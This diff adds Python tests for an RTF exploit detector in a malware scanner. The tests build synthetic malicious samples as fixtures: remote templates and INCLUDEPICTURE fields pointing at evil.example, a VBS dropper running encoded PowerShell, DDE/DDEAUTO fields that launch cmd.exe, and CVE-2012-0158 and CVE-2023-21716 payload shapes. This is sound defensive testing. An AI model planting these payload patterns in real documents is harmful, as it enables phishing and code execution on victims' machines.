@@ -1,0 +1,353 @@
+"""Spec 025 (DET-007c): RTF detection hardening, evasion, fuzz & anti-FP tests."""
+
+from __future__ import annotations
+
+import struct
+from pathlib import Path
+
+from malaz.analysis.clamav import ClamAVScanner
+from malaz.analysis.windows_av import WindowsDefenderScanner
+from malaz.core.dispatcher import Dispatcher
+from malaz.core.rtf_extract import (
+    _extract_package_stream,
+    _parse_ole1_header,
+    inspect_rtf_exploits,
+    iter_rtf_objects,
+)
+from malaz.models import AnalysisContext, RiskLevel, _is_incomplete_rule
+from malaz.pipelines.generic_pipeline import GenericPipeline
+
+
+def _no_av_dispatcher() -> Dispatcher:
+    return Dispatcher(
+        av_scanner=WindowsDefenderScanner(enabled=False),
+        clam_scanner=ClamAVScanner(enabled=False),
+    )
+
+
+def _ole1_embedded(class_name: bytes, native: bytes, topic: bytes = b"", item: bytes = b"") -> bytes:
+    def _lstr(b: bytes) -> bytes:
+        if not b:
+            return struct.pack("<I", 0)
+        z = b + b"\x00"
+        return struct.pack("<I", len(z)) + z
+
+    return (
+        b"\x01\x05\x00\x00"
+        + struct.pack("<I", 2)
+        + _lstr(class_name)
+        + _lstr(topic)
+        + _lstr(item)
+        + struct.pack("<I", len(native))
+        + native
+    )
+
+
+def _ole1_linked(
+    class_name: bytes,
+    topic: bytes,
+    item: bytes = b"",
+    network_name: bytes = b"",
+) -> bytes:
+    def _lstr(b: bytes) -> bytes:
+        if not b:
+            return struct.pack("<I", 0)
+        z = b + b"\x00"
+        return struct.pack("<I", len(z)) + z
+
+    return (
+        b"\x01\x05\x00\x00"
+        + struct.pack("<I", 1)
+        + _lstr(class_name)
+        + _lstr(topic)
+        + _lstr(item)
+        + _lstr(network_name)
+    )
+
+
+def _build_ole10_package(
+    label: bytes,
+    org_path: bytes,
+    temp_path: bytes,
+    data: bytes,
+    *,
+    flags2: int = 0x0000,
+    org_type: int = 0x0003,
+) -> bytes:
+    buf = bytearray()
+    buf += struct.pack("<H", 0x0002)
+    buf += label + b"\x00"
+    buf += org_path + b"\x00"
+    buf += struct.pack("<HH", flags2, org_type)
+    if org_type == 0x0003:
+        tp = temp_path + b"\x00"
+        buf += struct.pack("<I", len(tp)) + tp
+        buf += struct.pack("<I", len(data)) + data
+    return bytes(buf)
+
+
+def test_rtf_objocx_activex_flagged(tmp_path: Path):
+    """Spec 025: embedded \\objocx / \\objhtml ActiveX objects emit RTF_ACTIVE_OBJECT."""
+    rtf = b"{\\rtf1\\ansi{\\object\\objocx{\\*\\objclass Word.Document.8}{\\*\\objdata 01050000}}}"
+    f = inspect_rtf_exploits(rtf)
+    assert f.activex_object is True
+
+    # Also verify \objhtml
+    rtf_html = b"{\\rtf1\\ansi{\\object\\objhtml{\\*\\objdata 01050000}}}"
+    assert inspect_rtf_exploits(rtf_html).activex_object is True
+
+    # Anti-FP: literal escaped \\objocx or \objocx without \object/\objdata must NOT fire.
+    assert inspect_rtf_exploits(b"{\\rtf1\\ansi\\object Literal \\\\objocx text}").activex_object is False
+    assert inspect_rtf_exploits(b"{\\rtf1\\ansi Standalone \\objocx without object}").activex_object is False
+
+    p = tmp_path / "activex.rtf"
+    p.write_bytes(rtf)
+    res = _no_av_dispatcher().scan_path(p)
+    ids = {i.rule_id for i in res.all_indicators()}
+    assert "RTF_ACTIVE_OBJECT" in ids
+    assert res.risk_level in (RiskLevel.YELLOW, RiskLevel.RED)
+
+
+def test_rtf_trailing_payload_and_polyglot(tmp_path: Path):
+    """Spec 025: extra top-level groups and binary overlays after root '}' emit RTF_TRAILING_PAYLOAD."""
+    # Case 1: Extra top-level RTF groups (>= 2 groups, >= 256 non-ws bytes)
+    extra = b"{group_one_padding_1234567890_abcdef}" * 10
+    rtf_extra = b"{\\rtf1\\ansi Hello world}" + extra
+    assert inspect_rtf_exploits(rtf_extra).trailing_payload is True
+
+    # Case 2: Fake RTF header polyglot with binary high-entropy overlay
+    rtf_poly = b"{\\rtf1}" + bytes(range(128, 256)) * 4
+    assert inspect_rtf_exploits(rtf_poly).trailing_payload is True
+
+    # Case 3: Embedded ZIP magic hidden behind >4 KiB leading whitespace padding in tail
+    rtf_pad_magic = b"{\\rtf1\\ansi hi}" + (b" " * 5000) + b"PK\x03\x04" + b"A" * 300
+    assert inspect_rtf_exploits(rtf_pad_magic).trailing_payload is True
+
+    p = tmp_path / "poly.rtf"
+    p.write_bytes(rtf_extra)
+    res = _no_av_dispatcher().scan_path(p)
+    ids = {i.rule_id for i in res.all_indicators()}
+    assert "RTF_TRAILING_PAYLOAD" in ids
+    assert res.risk_level in (RiskLevel.YELLOW, RiskLevel.RED)
+
+
+def test_rtf_bin_skip_and_escaped_backslash_in_trailing_walk():
+    """Spec 025: \\binN raw bytes with '}' must NOT close root early; \\\\bin100 { is literal text."""
+    # Benign \pict\binN containing raw '}' bytes inside the binary image run:
+    raw_bin = b"\x00\xff}}}}}}not_closing_root" + b"X" * 300
+    benign_bin_rtf = (
+        b"{\\rtf1\\ansi{\\pict\\bin"
+        + str(len(raw_bin)).encode("ascii")
+        + b" "
+        + raw_bin
+        + b"} trailing text inside root "
+        + b"{sub1_long_group_padding}{sub2_long_group_padding}}"
+    )
+    f = inspect_rtf_exploits(benign_bin_rtf)
+    assert f.trailing_payload is False
+    assert f.inspect_truncated is False
+
+    # Escaped backslash before bin100 (\\bin100 {) must NOT skip 100 bytes:
+    escaped_bin_rtf = (
+        b"{\\rtf1\\ansi Path C:\\\\bin100 {inner} end}"
+        + b"{extra_one_padding_1234567890}" * 10
+    )
+    assert inspect_rtf_exploits(escaped_bin_rtf).trailing_payload is True
+
+    # \bin0 is a valid no-op; negative \bin-10 must not loop infinitely:
+    assert inspect_rtf_exploits(b"{\\rtf1\\ansi\\bin0\\bin-10 Hello}").trailing_payload is False
+
+    # \bin999999999 overflow must trigger inspect_truncated (Completeness Invariant!):
+    overflow_rtf = b"{\\rtf1\\ansi\\bin999999999 Hello}"
+    f_ov = inspect_rtf_exploits(overflow_rtf)
+    assert f_ov.inspect_truncated is True
+
+
+def test_rtf_objdata_numeric_param_obfuscation():
+    """Spec 025: \\objdata with numeric params (space/tab/CRLF/negative/11+ digits) unwraps cleanly."""
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    ole1 = _ole1_embedded(b"Equation.3", ole_payload)
+    hex_str = ole1.hex().encode("ascii")
+
+    for prefix in (
+        b"\\objdata123 ",
+        b"\\objdata0\t",
+        b"\\objdata-1\r\n",
+        b"\\objdata00000000001 ",
+    ):
+        rtf = b"{\\rtf1\\object{\\*" + prefix + hex_str + b"}}"
+        extracted = list(iter_rtf_objects(rtf))
+        assert len(extracted) == 1, f"failed for prefix {prefix!r}"
+        assert extracted[0][1] == ole_payload
+        assert inspect_rtf_exploits(rtf).equation_editor is True
+
+
+def test_rtf_remote_template_flagged():
+    """Spec 025: Word {\\*\\template ...} with external URL/UNC/hex-escaped/nested group fires."""
+    # Plain HTTPS + nested formatting group + case-insensitive
+    rtf_http = b"{\\rtf1{\\*\\TEMPLATE {\\f0 }https://evil.example/a.dotm}}"
+    assert inspect_rtf_exploits(rtf_http).remote_template is True
+
+    # Hex-escaped UNC (\\'5c\\'5c must stay \\\\, never collapsed to single \\!)
+    rtf_hex_unc = b"{\\rtf1{\\*\\template \\'5c\\'5cevil.example\\'5cshare\\'5ca.dotm}}"
+    assert inspect_rtf_exploits(rtf_hex_unc).remote_template is True
+
+    # Unicode \uN obfuscated https:// (h=104, t=116, t=116, p=112)
+    rtf_uni = b"{\\rtf1{\\*\\template \\u104?\\u116?\\u116?\\u112?://evil.example/x.dotm}}"
+    assert inspect_rtf_exploits(rtf_uni).remote_template is True
+
+    # Anti-FP: local template path, Windows device path \\?\ / \\.\, or prose C:\\template\\
+    local_t = b"{\\rtf1{\\*\\template C:\\\\Users\\\\Me\\\\Normal.dotm}}"
+    dev_t = b"{\\rtf1{\\*\\template \\\\\\\\?\\\\C:\\\\Normal.dotm}}"
+    prose_t = b"{\\rtf1 Body C:\\\\template\\\\doc see https://example.org}"
+    assert inspect_rtf_exploits(local_t).remote_template is False
+    assert inspect_rtf_exploits(dev_t).remote_template is False
+    assert inspect_rtf_exploits(prose_t).remote_template is False
+
+
+def test_rtf_package_script_extracted(tmp_path: Path):
+    """Spec 025: MS-OLEDS Package with temp_path priority extracts script payloads (.vbs/.hta)."""
+    vbs = b'CreateObject("WScript.Shell").Run "powershell -enc SQBFAFgA"'
+    # Spoofed label "Invoice.pdf" while temp_path is "dropper.vbs" + non-zero flags2
+    pkg_native = _build_ole10_package(
+        b"Invoice.pdf",
+        b"C:\\Users\\a\\Invoice.pdf",
+        b"C:\\Temp\\dropper.vbs",
+        vbs,
+        flags2=0x1234,
+        org_type=0x0003,
+    )
+    ole1 = _ole1_embedded(b"Package", pkg_native)
+    rtf = b"{\\rtf1\\object{\\*\\objdata " + ole1.hex().encode("ascii") + b"}}"
+
+    extracted = list(iter_rtf_objects(rtf))
+    assert len(extracted) == 1
+    name, payload, err = extracted[0]
+    assert err is None
+    assert name.endswith(".vbs"), f"expected .vbs from temp_path priority, got {name}"
+    assert payload == vbs
+
+    # Command-line package (org_type == 0x0001) flags linked_external -> RTF_ACTIVE_OBJECT
+    cmd_pkg = _build_ole10_package(b"run", b"cmd.exe /c whoami", b"", b"", org_type=0x0001)
+    cmd_hex = _ole1_embedded(b"Package", cmd_pkg).hex().encode("ascii")
+    rtf_cmd = b"{\\rtf1\\object{\\*\\objdata " + cmd_hex + b"}}"
+    assert inspect_rtf_exploits(rtf_cmd).linked_external is True
+
+    # Malformed Package with huge data_len must yield explicit error (never silent drop!)
+    bad_pkg = (
+        struct.pack("<H", 0x0002)
+        + b"a.vbs\x00a.vbs\x00"
+        + struct.pack("<HH", 0, 3)
+        + struct.pack("<I", 6)
+        + b"a.vbs\x00"
+        + struct.pack("<I", 0xFFFFFFFF)
+        + b"short"
+    )
+    bad_hex = _ole1_embedded(b"Package", bad_pkg).hex().encode("ascii")
+    rtf_bad = b"{\\rtf1\\object{\\*\\objdata " + bad_hex + b"}}"
+    bad_out = list(iter_rtf_objects(rtf_bad))
+    assert len(bad_out) == 1 and bad_out[0][2] is not None
+
+
+def test_rtf_inspect_limit_completeness(tmp_path: Path):
+    """Spec 025: Completeness Invariant - RTF_INSPECT_LIMIT is in _INCOMPLETE_RULES and >= YELLOW."""
+    assert _is_incomplete_rule("RTF_INSPECT_LIMIT") is True
+
+    rtf = b"{\\rtf1\\ansi\\bin999999999 Hello}"
+    ctx = AnalysisContext(path=Path("big.rtf"), data=rtf, size=len(rtf), detected_type="rtf")
+    inds = GenericPipeline().analyze(ctx)
+    ids = {i.rule_id for i in inds}
+    assert "RTF_INSPECT_LIMIT" in ids
+
+    p = tmp_path / "ov.rtf"
+    p.write_bytes(rtf)
+    res = _no_av_dispatcher().scan_path(p)
+    assert res.is_incomplete is True
+    assert res.risk_level in (RiskLevel.YELLOW, RiskLevel.RED)
+
+
+def test_rtf_linked_ole1_and_mscomctl_and_fonttbl():
+    """Spec 025: Linked OLE1, CVE-2012-0158 CLSID/ProgID, and CVE-2023-21716 fonttbl."""
+    # Linked OLE1 with long (>256B) URL in NetworkName (no truncation bypass!)
+    long_url = b"\\\\evil.example\\share\\" + b"a" * 300 + b".hta"
+    linked = _ole1_linked(b"OLE2Link", b"local", b"item", long_url)
+    rtf_link = b"{\\rtf1\\object{\\*\\objdata " + linked.hex().encode("ascii") + b"}}"
+    f_link = inspect_rtf_exploits(rtf_link)
+    assert f_link.linked_external is True
+    assert f_link.dangerous_ole_class is True
+
+    # Versioned ProgID MSComctlLib.ListViewCtrl.2 + CVE-2012-0158 ListView CLSID
+    clsid_lv = bytes.fromhex("4bf0d1bd8b85d111b16a00c0f0283628")
+    lv_ole = _ole1_embedded(b"MSComctlLib.ListViewCtrl.2", clsid_lv + b"\x00" * 32)
+    rtf_lv = b"{\\rtf1\\object{\\*\\objdata " + lv_ole.hex().encode("ascii") + b"}}"
+    assert inspect_rtf_exploits(rtf_lv).dangerous_ole_class is True
+
+    # CVE-2023-21716: decoy first \fonttbl + second malicious \fonttbl with 2100 entries (unbraced & prefixed)
+    mal_ft = b"{\\fonttbl{\\f0 Arial;}}{\\fonttbl" + b"".join(
+        f"\\flomajor\\f{i} A;".encode("ascii") for i in range(2100)
+    ) + b"}"
+    rtf_ft = b"{\\rtf1\\ansi" + mal_ft + b"Hello}"
+    assert inspect_rtf_exploits(rtf_ft).fonttbl_overflow is True
+
+    # Fuzz/bounds: huge negative/unsigned OLE1 lengths never crash or OOM
+    for bad in (
+        b"\x01\x05\x00\x00\x02\x00\x00\x00\xff\xff\xff\xff",
+        b"\x01\x05\x00\x00\x01\x00\x00\x00\x04\x00\x00\x00abc\x00\xff\xff\xff\x7f",
+    ):
+        hdr = _parse_ole1_header(bad)
+        assert hdr is None or hdr.malformed is True
+    assert _extract_package_stream(b"\x02\x00no_nul_terminator")[:2] == (None, None)
+
+
+def test_rtf_fldinst_hardening_and_anti_fp():
+    """Spec 025: \\fldinst catches DDEAUTO/DDE+exec/hex-obf INCLUDEPICTURE but NEVER FPs on HYPERLINK."""
+    # Malicious: hex-escaped INCLUDEPICTURE + external URL
+    rtf_inc = b"{\\rtf1{\\field{\\*\\fldinst \\'49NCLUDEPICTURE \"https://evil.example/x.png\"}}}"
+    assert inspect_rtf_exploits(rtf_inc).external_field is True
+
+    # Malicious: Unicode-escaped DDEAUTO
+    rtf_dde = b"{\\rtf1{\\field{\\*\\fldinst \\u68?\\u68?EAUTO c:\\\\windows\\\\system32\\\\cmd.exe}}}"
+    assert inspect_rtf_exploits(rtf_dde).external_field is True
+
+    # Malicious: DDE with PowerShell target
+    rtf_dde2 = b"{\\rtf1{\\field{\\*\\fldinst DDE powershell \"-c calc\"}}}"
+    assert inspect_rtf_exploits(rtf_dde2).external_field is True
+
+    # CRITICAL Anti-FP: benign Word HYPERLINK must NEVER match 'link' inside HYPERLINK!
+    rtf_hl = b'{\\rtf1{\\field{\\*\\fldinst HYPERLINK "https://www.example.org/docs"}{\\fldrslt Click}}}'
+    assert inspect_rtf_exploits(rtf_hl).external_field is False
+
+    # Anti-FP: benign prose with "DDE" in a TOC/XE field
+    rtf_xe = b'{\\rtf1{\\field{\\*\\fldinst XE "DDE Beispieltext"}}}'
+    assert inspect_rtf_exploits(rtf_xe).external_field is False
+
+
+def test_rtf_benign_real_world_patterns_zero_fp():
+    """Spec 025: real Word/WordPad/LibreOffice patterns stay 100% clean (0 FP)."""
+    # 1. Word RTF with \datastore + \themedata + \rtlch + trailing NUL/CRLF padding
+    word_rtf = (
+        b"{\\rtf1\\ansi{\\fonttbl{\\f0 Calibri;}}"
+        b"{\\*\\themedata 504b030400000000}"
+        b"{\\*\\datastore 0105000002000000180000004d73786d6c3200000000000000000000}"
+        b"{\\rtlch Hello} Normal text.}\r\n\x00\x00\x00\x00" * 1
+    )
+    # 2. Multi-page Word RTF with >2,500 body font runs {\f1 text} (outside \fonttbl!)
+    body_runs = b"{\\rtf1\\ansi{\\fonttbl{\\f0 Arial;}{\\f1 Times;}}" + b"{\\f1 word }" * 2500 + b"}"
+    # 3. Legacy Word-2003 single trailing group after '}'
+    legacy_rtf = b"{\\rtf1\\ansi Hello world}{\\*\\generator Msftedit 5.41.15.1507; " + b"x" * 300 + b"}"
+    # 4. Short UTF-8 trailing comment (<256 bytes)
+    short_tail = b"{\\rtf1\\ansi Hello}" + "Kommentar mit Umlauten äöü".encode()
+
+    for sample in (word_rtf, body_runs, legacy_rtf, short_tail):
+        f = inspect_rtf_exploits(sample)
+        assert not f.obfuscated_header
+        assert not f.equation_editor
+        assert not f.auto_object
+        assert not f.activex_object
+        assert not f.external_field
+        assert not f.remote_template
+        assert not f.linked_external
+        assert not f.dangerous_ole_class
+        assert not f.fonttbl_overflow
+        assert not f.trailing_payload
+        assert not f.inspect_truncated
